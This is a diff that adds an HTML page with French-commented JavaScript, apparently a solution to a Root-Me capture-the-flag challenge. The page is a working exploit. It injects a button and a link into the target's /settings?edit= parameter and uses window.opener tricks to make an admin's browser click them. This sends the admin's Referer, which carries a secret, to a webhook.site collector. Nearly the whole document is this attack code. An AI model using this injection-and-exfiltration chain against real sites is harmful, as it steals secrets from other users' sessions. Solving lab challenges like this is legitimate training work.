@@ -1,0 +1,18 @@
+<!doctype html><html><head><meta charset="utf-8"></head><body>M<script>
+var CH   = 'http://challenge01.root-me.org:58010';
+var WH   = '//webhook.site/87a18de0-411b-44b4-a877-a5bf7d257fb2/';          // ton webhook (reçoit le Referer)
+var SELF = location.origin + location.pathname;
+var step = new URLSearchParams(location.search).get('step');
+
+if (step === 'go') {              // fenêtre qui clique le bouton "go" chez l'admin
+  setTimeout(function(){ location = CH + '/settings?edit=opener.go.click'; }, 3000);
+} else if (step === 'leak') {     // fenêtre qui clique l'ancre "leak"
+  setTimeout(function(){ location = CH + '/settings?edit=opener.leak.click'; }, 7000);
+} else {                          // page principale
+  var INJ2 = '<a id=leak href="' + WH + '?x=1" referrerpolicy="unsafe-url">L</a>';
+  var INJ  = '<button id=go type=submit form=editSecret formmethod=get formaction=/settings name=edit value=\'' + INJ2 + '\'>go</button>';
+  window.open(SELF + '?step=go',   'ego');          // opener = cette page
+  window.open(SELF + '?step=leak', 'eleak');
+  setTimeout(function(){ location = CH + '/settings?edit=' + encodeURIComponent(INJ); }, 120);
+}
+</script></body></html>
